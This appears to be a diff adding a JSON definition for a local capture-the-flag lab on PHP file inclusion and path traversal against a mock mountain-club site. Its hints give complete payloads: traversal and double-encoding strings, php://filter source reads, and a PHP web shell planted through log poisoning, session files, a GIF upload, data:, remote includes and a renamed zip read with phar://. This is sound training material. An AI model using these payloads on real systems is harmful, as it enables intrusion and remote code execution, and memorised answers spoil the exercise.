@@ -1,0 +1,220 @@
+{
+  "id": "file-inclusion",
+  "order": 140,
+  "title": "File inclusion and path traversal",
+  "flag_prefix": "lfi",
+  "app": "Cairn",
+  "app_kind": "a mountain club's website",
+  "summary": "Twelve sections that each show a file chosen in the address. Traversal, four filters to get past, PHP source through php://filter, and six ways from a file to a shell: the access log, the session, an uploaded picture, data: and php://input, a remote include, and an archive read with phar://.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "one PHP program per section"
+  ],
+  "compose": "file-inclusion",
+  "services": [
+    {
+      "name": "Cairn",
+      "url": "http://127.0.0.1:8260"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8261"
+    }
+  ],
+  "brief": [
+    "Cairn is the website of a mountain club: trails, huts, maps, a newsletter, photographs. Every section shows you a file, and the address says which one. Each section chooses the file a little differently, and each one keeps a key.",
+    "The first five keys are in secret.txt, in the folder of their section: reading any file is enough. The newsletter's key is in its config.php, which PHP runs instead of showing. The last six are in a file whose name you cannot guess: to find it you have to run a command on the server."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8260. The exploit server on localhost:8261 is your own machine: it serves what you store and logs what it receives.",
+    "Flags look like FLAG{lfi_xxxxxxxx} and are dealt again for every new container. Every section's page says where its key is, and /about says how the site is built.",
+    "The sections show PHP's warnings. Read them: they name the function that opened the file and the exact path it tried.",
+    "A parameter can be 600 characters long at most.",
+    "You are meant to run commands in the last six sections. Each section has its own account: a shell in one of them does not read the key of another.",
+    "The web server's log starts empty on every start. If you break it with PHP that does not parse, `docker compose restart file-inclusion` gives you a clean one. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "guide",
+      "tier": "easy",
+      "points": 100,
+      "title": "Trail guide",
+      "where": "/guide",
+      "objective": "Each trail is a page, and the address says which: ?page=coast.html. Read /srv/cairn/guide/secret.txt.",
+      "hints": [
+        "The name in the address is looked for in a folder, pages/. Nothing says the name cannot be a path.",
+        "../ goes up one folder. The key is one folder above pages/. Any other file of the system is a few more ../ away: try /etc/passwd.",
+        "?page=../secret.txt"
+      ],
+      "technique": "Path traversal with ../",
+      "ref": "#traversal"
+    },
+    {
+      "id": "maps",
+      "tier": "easy",
+      "points": 100,
+      "title": "Map sheets",
+      "where": "/maps",
+      "objective": "Sheet names with \"..\" are refused, so nobody leaves the folder of the sheets. Read /srv/cairn/maps/secret.txt anyway.",
+      "hints": [
+        "Ask for ../secret.txt and read the refusal. That is the only thing it refuses.",
+        "A path does not have to climb. One that starts with / starts from the top and needs no \"..\" at all.",
+        "?sheet=/srv/cairn/maps/secret.txt"
+      ],
+      "technique": "Absolute path past a filter on ..",
+      "ref": "#filters"
+    },
+    {
+      "id": "lang",
+      "tier": "medium",
+      "points": 200,
+      "title": "Welcome",
+      "where": "/lang",
+      "objective": "This section takes \"../\" out of the name before it opens the file. Read /srv/cairn/lang/secret.txt.",
+      "hints": [
+        "Ask for ../secret.txt and read the warning: it shows the path that was opened, and what is missing from what you sent.",
+        "\"../\" is taken out once, in one pass. Write something that still has a \"../\" in it after that: what is left of ....// when the ../ in its middle is removed?",
+        "?lang=....//secret.txt"
+      ],
+      "technique": "A filter that removes ../ once: ....//",
+      "ref": "#filters"
+    },
+    {
+      "id": "huts",
+      "tier": "medium",
+      "points": 200,
+      "title": "Mountain huts",
+      "where": "/huts",
+      "objective": "Names with \"..\" or \"/\" are refused, encoded or not. Read /srv/cairn/huts/secret.txt.",
+      "hints": [
+        "%2e%2e%2f is refused like ../ because PHP decodes the address before the check sees it. So what does the check see if you encode the % sign as well?",
+        "Try ?hut=a%2541 and read the warning: the file it looked for is huts/aA. The name is decoded a second time, after the check.",
+        "Encode twice: ?hut=%252e%252e%252fsecret.txt"
+      ],
+      "technique": "Double URL encoding",
+      "ref": "#filters"
+    },
+    {
+      "id": "gear",
+      "tier": "medium",
+      "points": 200,
+      "title": "Gear lists",
+      "where": "/gear",
+      "objective": "The address carries the whole path of the list, and it is checked: it has to start with /srv/cairn/gear/lists/. Read /srv/cairn/gear/secret.txt.",
+      "hints": [
+        "Ask for /etc/passwd and read the refusal. The check is about how the path starts.",
+        "A path can start in the right folder and end somewhere else.",
+        "?list=/srv/cairn/gear/lists/../secret.txt"
+      ],
+      "technique": "A check on the start of the path, then ../",
+      "ref": "#filters"
+    },
+    {
+      "id": "news",
+      "tier": "medium",
+      "points": 200,
+      "title": "Newsletter",
+      "where": "/news",
+      "objective": "Every issue is a PHP template, and the key is in /srv/cairn/news/config.php. Loading config.php shows nothing, because PHP runs it. Read its source.",
+      "hints": [
+        "Ask for an issue that does not exist and read the warning: the function is include, and .php is added after the name. ?issue=config is found, runs, and prints nothing.",
+        "PHP has addresses of its own. php://filter passes a file through a filter before include gets it, and a file turned into base64 is not PHP any more.",
+        "?issue=php://filter/convert.base64-encode/resource=config and then decode the long line with base64 --decode"
+      ],
+      "technique": "Reading PHP source with php://filter",
+      "ref": "#source"
+    },
+    {
+      "id": "stats",
+      "tier": "hard",
+      "points": 300,
+      "title": "Visitor statistics",
+      "where": "/stats",
+      "objective": "The reports are included, with reports/ in front of the name, and this section may open two folders: its own and /var/log/cairn. Run a command and read the key-….txt file of /srv/cairn/stats.",
+      "hints": [
+        "include runs any PHP it finds in a file, whatever the file is for. Which file in /var/log/cairn can you write a line into, without an account, from where you are?",
+        "The web server writes one line per request in access.log, with the name of the browser (the User-Agent header) exactly as it was sent.",
+        "curl -s -o /dev/null -A '<?php system($_GET[0]); ?>' http://127.0.0.1:8260/  and then ?report=../../../../var/log/cairn/access.log&0=ls . No quotes inside the PHP: the log escapes them."
+      ],
+      "technique": "Log poisoning: the access log, included",
+      "ref": "#poisoning"
+    },
+    {
+      "id": "badges",
+      "tier": "hard",
+      "points": 300,
+      "title": "Badges",
+      "where": "/badges",
+      "objective": "The section remembers your trail name. Badges are included with badges/ in front, and the section may open its own folder and the one where sessions are kept. Run a command and read the key-….txt file of /srv/cairn/badges.",
+      "hints": [
+        "Where is your trail name between two visits? /about says where sessions are kept, and your PHPSESSID cookie says which file is yours.",
+        "The session file holds the name exactly as you typed it. If the name is PHP code, the file has PHP code in it.",
+        "Set the trail name to <?php system($_GET[0]); ?> and then ?badge=../../../../var/lib/cairn/sessions/sess_YOUR_PHPSESSID&0=ls"
+      ],
+      "technique": "Session file poisoning",
+      "ref": "#poisoning"
+    },
+    {
+      "id": "photos",
+      "tier": "hard",
+      "points": 300,
+      "title": "Summit photos",
+      "where": "/photos",
+      "objective": "Members can upload a picture: the extension and the first bytes have to be a picture's. Albums are included with albums/ in front. Run a command and read the key-….txt file of /srv/cairn/photos.",
+      "hints": [
+        "Two halves: a file you can put on the server, and an include that can reach it. The page tells you where uploads are kept and what yours is called.",
+        "The upload looks at the name and at how the file starts. It does not look at the rest. A GIF starts with the six letters GIF89a.",
+        "printf 'GIF89a<?php system($_GET[0]); ?>' > cairn.gif , upload it, and then ?album=../uploads/STORED_NAME&0=ls"
+      ],
+      "technique": "An uploaded picture with PHP in it, included",
+      "ref": "#poisoning"
+    },
+    {
+      "id": "themes",
+      "tier": "hard",
+      "points": 300,
+      "title": "Seasons",
+      "where": "/themes",
+      "objective": "Nothing is put in front of the theme's name or after it, remote includes are switched on, and addresses that start with http:// or ftp:// are refused. This section may only open its own folder. Run a command and read its key-….txt file.",
+      "hints": [
+        "http and ftp are not the only kinds of address PHP understands, and some of them do not open a file at all.",
+        "data: carries the content in the address itself. php://input is the body of the request you are sending.",
+        "?theme=data:text/plain,<?php system($_GET[0]); ?>&0=ls  with the theme URL-encoded. Or POST the code as the body to ?theme=php://input&0=ls"
+      ],
+      "technique": "Code in the address: data: and php://input",
+      "ref": "#wrappers"
+    },
+    {
+      "id": "notices",
+      "tier": "hard",
+      "points": 300,
+      "title": "Partner noticeboards",
+      "where": "/notices",
+      "objective": "The notices of partner clubs are read from the partners' own sites: only addresses that start with http:// or https:// are accepted. Run a command and read the key-….txt file of /srv/cairn/notices.",
+      "hints": [
+        "The page does not show what the address answers: it includes it. What would a web server have to answer for that to matter?",
+        "Your exploit server answers with whatever you store, as plain text. Store a page whose body is PHP: it will not run on your server, it will run on the club's.",
+        "Store /notice.txt with the body <?php system($_GET[0]); ?> and then ?from=http://localhost:8261/notice.txt&0=ls"
+      ],
+      "technique": "Remote file inclusion",
+      "ref": "#remote"
+    },
+    {
+      "id": "postcards",
+      "tier": "final",
+      "points": 500,
+      "title": "Postcards",
+      "where": "/postcards",
+      "objective": "The closed case: .php is added to the card's name, remote includes are off, the section may only open its own folder, and names that start with php:, data:, http:, ftp:, zip:, glob:, expect: or file: are refused. You can upload a file, as long as it is called .jpg, .jpeg, .png or .gif. Run a command and read the key-….txt file of /srv/cairn/postcards.",
+      "hints": [
+        "What you include has to end in .php, and what you upload cannot. So the upload is not the file you include: it is what the file is in.",
+        "An archive holds files with any name, and the archive itself can be called anything. One of PHP's wrappers reads a file inside an archive, zip or tar, and it is not on the list of refused names.",
+        "printf '<?php system($_GET[0]); ?>' > x.php; zip front.zip x.php; mv front.zip front.jpg , upload it, and then ?card=phar://uploads/STORED_NAME/x&0=ls"
+      ],
+      "technique": "An archive called .jpg, a .php inside it, and phar://",
+      "ref": "#archives"
+    }
+  ]
+}
